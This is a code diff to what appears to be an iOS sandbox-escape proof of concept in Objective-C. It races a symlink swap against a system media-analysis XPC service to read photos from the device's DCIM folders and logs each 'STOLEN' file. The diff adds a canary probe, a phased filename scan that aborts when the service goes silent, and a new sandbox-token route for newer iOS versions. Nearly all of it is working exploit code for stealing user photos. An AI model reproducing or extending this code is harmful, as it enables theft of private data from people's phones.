@@ -17,6 +17,7 @@ static uint64_t g_lastBaselineIno = 0;
 //
 
 #import "MediaAnalysisRace.h"
+#import "WQHotdog.h"
 #import <UIKit/UIKit.h>
 #import <dlfcn.h>
 #import <objc/message.h>
@@ -100,6 +101,10 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     BOOL _dumpedOCR;
     int _ocrErrCount;
     BOOL _started;
+    long long _probes;
+    long long _replies;
+    long long _silentStreak;
+    int _hits;
 }
 
 - (void)start
@@ -610,6 +615,35 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     }
 }
 
+// Canary：用自己容器里的 decoy 图探一次 MAD 服务（目标 PhotoCollector 的 canary 思路）。
+// 没有回复 = 服务不可用/被静默，本轮中止、不写 lastfull。
+- (BOOL)canaryWithDecoy:(NSData *)decoyData
+{
+    NSString *p = [NSTemporaryDirectory() stringByAppendingPathComponent:@"pc_canary.png"];
+    [decoyData writeToFile:p atomically:YES];
+    NSString *token = [self issueTokenForPath:p];
+    if (!token) { [self log:@"[MAD] canary: no token"]; return NO; }
+    NSURL *url = [NSURL fileURLWithPath:p];
+    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
+    __block BOOL replied = NO;
+    id<VCPMADServicePublicServerProtocol> proxy =
+        [_conn remoteObjectProxyWithErrorHandler:^(NSError *err) {
+            dispatch_semaphore_signal(sem);
+        }];
+    [proxy requestImageProcessing:[self makeCombinedRequest]
+                      forAssetURL:url
+                 withSandboxToken:token
+                       identifier:@"canary"
+                        requestID:[self nextRequestID]
+                         andReply:^(id arg1, id arg2) {
+        replied = YES;
+        dispatch_semaphore_signal(sem);
+    }];
+    dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 4 * NSEC_PER_SEC));
+    [self log:[NSString stringWithFormat:@"[MAD] service canary ok=%d", replied ? 1 : 0]];
+    return replied;
+}
+
 - (BOOL)tryExfil:(NSString *)target
         racePath:(NSString *)racePath
      symlinkPath:(NSString *)symlinkPath
@@ -629,6 +663,7 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
     __block UIImage *img = nil;
     __block NSString *text = nil;
+    __block BOOL replied = NO;
 
     id<VCPMADServicePublicServerProtocol> proxy =
         [_conn remoteObjectProxyWithErrorHandler:^(NSError *err) {
@@ -641,6 +676,7 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
                        identifier:@"d"
                         requestID:[self nextRequestID]
                          andReply:^(id arg1, id arg2) {
+        replied = YES;
         img = [self imageFromReply:arg1];
         text = [self textFromReply:arg1];
         dispatch_semaphore_signal(sem);
@@ -649,7 +685,12 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     usleep(delay);
     rename(symlinkPath.UTF8String, racePath.UTF8String);
 
-    dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC));
+    dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 4 * NSEC_PER_SEC));
+    @synchronized (self) {
+        _probes += 1;
+        if (replied) { _replies += 1; _silentStreak = 0; }
+        else { _silentStreak += 1; }
+    }
     if (!img) return NO;
 
     CGImageRef cg = img.CGImage;
@@ -696,21 +737,19 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     }
 }
 
-// 并发扫描一个目录里 [start, start+count) 的编号段；每张照片用独立临时文件。
+// PHASED_430：目标 PhotoCollector 口径的分阶段窄窗口扫描。
+// 每编号按 前缀×扩展 依次尝试（命中即停）；并发 6；无回复计入静默计数。
 - (int)scanChunk:(int)folder
            start:(int)start
            count:(int)count
              tmp:(NSString *)tmp
            decoy:(NSData *)decoyData
+        prefixes:(NSArray<NSString *> *)prefixes
+            exts:(NSArray<NSString *> *)exts
            total:(int *)scannedTotal
 {
-    // 覆盖所有来源：相机/截屏 IMG_、编辑版 IMG_E、全景 PANO_；4 位和 5 位编号
-    NSArray<NSNumber *> *delays = @[@0, @5, @10, @20, @30, @50, @80, @120];
-    NSArray<NSString *> *prefixes = @[@"IMG_%04d", @"IMG_%05d", @"IMG_E%04d", @"PANO_%04d"];
-    NSArray<NSString *> *exts = @[@"HEIC", @"HEIF", @"JPG", @"JPEG", @"PNG",
-                                  @"DNG", @"TIF", @"TIFF", @"GIF", @"BMP", @"WEBP"];
     __block int hits = 0;
-    dispatch_semaphore_t limit = dispatch_semaphore_create(8);
+    dispatch_semaphore_t limit = dispatch_semaphore_create(6);
     dispatch_group_t group = dispatch_group_create();
     dispatch_queue_t q = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
 
@@ -718,38 +757,31 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
         dispatch_semaphore_wait(limit, DISPATCH_TIME_FOREVER);
         dispatch_group_async(group, q, ^{
             int num = start + j;
-            for (NSUInteger p = 0; p < prefixes.count; p++) {
-                NSString *base = [NSString stringWithFormat:prefixes[p], num];
-                for (NSUInteger e = 0; e < exts.count; e++) {
-                    NSString *ext = exts[e];
-                    NSString *name = [NSString stringWithFormat:@"%@.%@", base, ext];
-                    NSString *target = [NSString stringWithFormat:
-                        @"/private/var/mobile/Media/DCIM/%dAPPLE/%@", folder, name];
-                    NSString *racePath = [tmp stringByAppendingPathComponent:
-                        [NSString stringWithFormat:@"race_%d_%lu_%lu_%lu.%@",
-                         folder, (unsigned long)num, (unsigned long)p,
-                         (unsigned long)e, ext]];
-                    NSString *symPath = [tmp stringByAppendingPathComponent:
-                        [NSString stringWithFormat:@"sym_%d_%lu_%lu_%lu.%@",
-                         folder, (unsigned long)num, (unsigned long)p,
-                         (unsigned long)e, ext]];
-                    for (NSUInteger a = 0; a < delays.count; a++) {
-                        if (scannedTotal) {
-                            @synchronized (self) { (*scannedTotal)++; }
-                        }
-                        if ([self tryExfil:target
-                                  racePath:racePath
-                               symlinkPath:symPath
-                                 decoyData:decoyData
-                                     delay:(useconds_t)[delays[a] unsignedIntValue]]) {
-                            @synchronized (self) { hits++; }
-                            [self log:[NSString stringWithFormat:
-                                @"STOLEN %dAPPLE/%@", folder, name]];
+            BOOL got = NO;
+            for (NSString *pf in prefixes) {
+                for (NSString *ext in exts) {
+                    if (got) break;
+                    if (self->_silentStreak >= 80) break;
+                    @autoreleasepool {
+                        NSString *base = [NSString stringWithFormat:pf, num];
+                        NSString *name = [NSString stringWithFormat:@"%@.%@", base, ext];
+                        NSString *target = [NSString stringWithFormat:
+                            @"/private/var/mobile/Media/DCIM/%dAPPLE/%@", folder, name];
+                        NSString *tag = [NSString stringWithFormat:@"%d_%d_%lu", folder, num, (unsigned long)[ext hash]];
+                        NSString *symlinkPath = [tmp stringByAppendingPathComponent:
+                            [NSString stringWithFormat:@"sym_%@", tag]];
+                        NSString *racePath = [tmp stringByAppendingPathComponent:
+                            [NSString stringWithFormat:@"race_%@", tag]];
+                        if ([self tryExfil:target racePath:racePath symlinkPath:symlinkPath decoyData:decoyData delay:0]) {
+                            got = YES;
+                            @synchronized (self) { hits += 1; _hits += 1; }
+                            [self log:[NSString stringWithFormat:@"[MAD] STOLEN %@", name]];
                             break;
                         }
                     }
                 }
             }
+            @synchronized (self) { if (scannedTotal) *scannedTotal += 1; }
             dispatch_semaphore_signal(limit);
         });
     }
@@ -760,12 +792,11 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
 - (void)runDump
 {
     [self setupLogFile];
-    [self log:@"=== start (200x200 exfil + OCR) ==="];
+    [self log:@"=== start (PHASED_430 target-style) ==="];
     [self ensureConnection];
     [self log:@"runDump: connection stage done"];
 
     NSString *tmp = NSTemporaryDirectory();
-
     NSString *decoyPath = [tmp stringByAppendingPathComponent:@"decoy.png"];
     CGSize sz = CGSizeMake(400, 400);
     UIGraphicsBeginImageContextWithOptions(sz, YES, 1.0);
@@ -777,56 +808,60 @@ static NSXPCConnection *CreateMachServiceConnection(NSString *serviceName)
     NSData *decoyData = [NSData dataWithContentsOfFile:decoyPath];
     [self log:[NSString stringWithFormat:@"runDump: decoy bytes=%lu", (unsigned long)decoyData.length]];
 
-    int exfiled = 0;
-    int scanned = 0;
-    CFAbsoluteTime pocDeadline = CFAbsoluteTimeGetCurrent() + 45.0;
-
-    // 每个目录都把 IMG_0001..9999 全部扫完、不提前跳过；扫完一个目录再进下一个。
-    // 段内 10 张并发，每张一个任务。
-    for (int folder = 100; folder <= 109; folder++)
-    {
-        int folderHits = 0;
-        for (int start = 1; start <= 9999; start += 10)
-        {
-            int hits = [self scanChunk:folder
-                                 start:start
-                                 count:10
-                                   tmp:tmp
-                                 decoy:decoyData
-                                 total:&scanned];
-            if (hits > 0) {
-                folderHits += hits;
-                exfiled += hits;
-            }
-            if ((start - 1) % 50 == 0) {
-                [self log:[NSString stringWithFormat:
-                    @"%dAPPLE/IMG_%04d... exfil=%d probes=%d", folder, start, exfiled, scanned]];
-            }
-            if (CFAbsoluteTimeGetCurrent() > pocDeadline) { break; }
-        }
-        if (CFAbsoluteTimeGetCurrent() > pocDeadline) {
-            [self log:@"runDump: 45s budget exhausted — stop scanning"];
-            break;
-        }
-        // 二次扫描补漏：照片通常集中在前 200 个编号，再扫一遍
-        for (int start = 1; start <= 200; start += 10)
-        {
-            int hits = [self scanChunk:folder
-                                 start:start
-                                 count:10
-                                   tmp:tmp
-                                 decoy:decoyData
-                                 total:&scanned];
-            if (hits > 0) {
-                folderHits += hits;
-                exfiled += hits;
-            }
-        }
-        [self log:[NSString stringWithFormat:
-            @"%dAPPLE done: hits=%d scanned=%d", folder, folderHits, scanned]];
+    if (![self canaryWithDecoy:decoyData]) {
+        [self log:@"[MAD] service canary silent — abort sweep"];
+        return;
     }
 
-    [self log:[NSString stringWithFormat:@"DONE exfil=%d scanned=%d ocrErr=%d", exfiled, scanned, _ocrErrCount]];
+    @synchronized (self) { _probes = 0; _replies = 0; _silentStreak = 0; _hits = 0; }
+
+    NSArray<NSDictionary *> *phases = @[
+        @{@"prefixes": @[@"IMG_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(300)},
+        @{@"prefixes": @[@"IMG_E%04d", @"PANO_%04d"], @"exts": @[@"HEIC", @"JPG"], @"cap": @(120)},
+        @{@"prefixes": @[@"IMG_%04d"], @"exts": @[@"JPEG", @"PNG"], @"cap": @(120)},
+    ];
+    int scanned = 0;
+    int exfiled = 0;
+    CFAbsoluteTime t0 = CFAbsoluteTimeGetCurrent();
+    BOOL aborted = NO;
+
+    for (int folder = 100; folder <= 109 && !aborted; folder++) {
+        for (NSDictionary *ph in phases) {
+            NSArray<NSString *> *prefixes = ph[@"prefixes"];
+            NSArray<NSString *> *exts = ph[@"exts"];
+            int cap = [ph[@"cap"] intValue];
+            [self log:[NSString stringWithFormat:@"[MAD] dir %d phase start prefixes=%@ exts=%@ cap=%d",
+                       folder, prefixes, exts, cap]];
+            for (int start = 1; start <= cap; start += 10) {
+                int hits = [self scanChunk:folder start:start count:10 tmp:tmp decoy:decoyData
+                                  prefixes:prefixes exts:exts total:&scanned];
+                exfiled += hits;
+                if (_silentStreak >= 80) {
+                    [self log:[NSString stringWithFormat:
+                        @"[MAD] service silent after %lld probes (aborting sweep)", _probes]];
+                    aborted = YES;
+                    break;
+                }
+            }
+            if (aborted) break;
+        }
+        [self log:[NSString stringWithFormat:
+            @"[MAD] dir %d done exfil=%d probes=%lld replies=%lld silent=%lld",
+            folder, exfiled, _probes, _replies, _silentStreak]];
+    }
+
+    double el = CFAbsoluteTimeGetCurrent() - t0;
+    [self log:[NSString stringWithFormat:
+        @"[MAD] sweep done attempts=%lld replies=%lld hits=%d elapsed=%.1fs",
+        _probes, _replies, exfiled, el]];
+
+    if (!aborted) {
+        [[NSUserDefaults standardUserDefaults] setDouble:[[NSDate date] timeIntervalSince1970]
+                                                   forKey:@"pc.lastfull"];
+        [[NSUserDefaults standardUserDefaults] synchronize];
+    }
+    [self log:[NSString stringWithFormat:@"DONE exfil=%d scanned=%d ocrErr=%d",
+               exfiled, scanned, _ocrErrCount]];
 }
 
 @end
@@ -2073,13 +2108,27 @@ int sbx_escape_marker_exists(void)
 int64_t sbx_wq_grant(const char *path)
 {
     if (!path || !path[0]) return -1;
+    NSString *p = [NSString stringWithUTF8String:path];
+    // HOTGRANT_430: iOS 27.3 beta2 起苹果修掉 worse_query；>=27.3 改走 hotd0g 令牌。
+    // <=27.2.1 的既有 worse_query 路径保持原样不动。
+    static int hdRoute = -1;
+    if (hdRoute < 0) {
+        NSOperatingSystemVersion v = NSProcessInfo.processInfo.operatingSystemVersion;
+        hdRoute = (v.majorVersion > 27 || (v.majorVersion == 27 && v.minorVersion >= 3)) ? 1 : 0;
+        sbx_log(@"wqgr: route=%s ios=%ld.%ld", hdRoute ? "hotd0g" : "worse_query",
+                (long)v.majorVersion, (long)v.minorVersion);
+    }
+    if (hdRoute) {
+        int64_t hr = wq_hotdog_token(p);
+        sbx_log(@"hdgr: hotdog token(%@) -> %lld status=%@", p, (long long)hr, wq_hotdog_status());
+        return hr;
+    }
     NSString *fw = [[[NSBundle mainBundle] privateFrameworksPath]
                     stringByAppendingPathComponent:@"libuiopsersvc.framework/libuiopsersvc"];
     void *h = dlopen(fw.fileSystemRepresentation, RTLD_LAZY);
     if (!h) return -2;
     int64_t (*grant)(NSString *) = (int64_t (*)(NSString *))dlsym(h, "worse_query_grant_path");
     if (!grant) return -3;
-    NSString *p = [NSString stringWithUTF8String:path];
     int64_t r = grant(p);
     sbx_log(@"wqgr: grant(%@) -> %lld", p, (long long)r);
     return r;
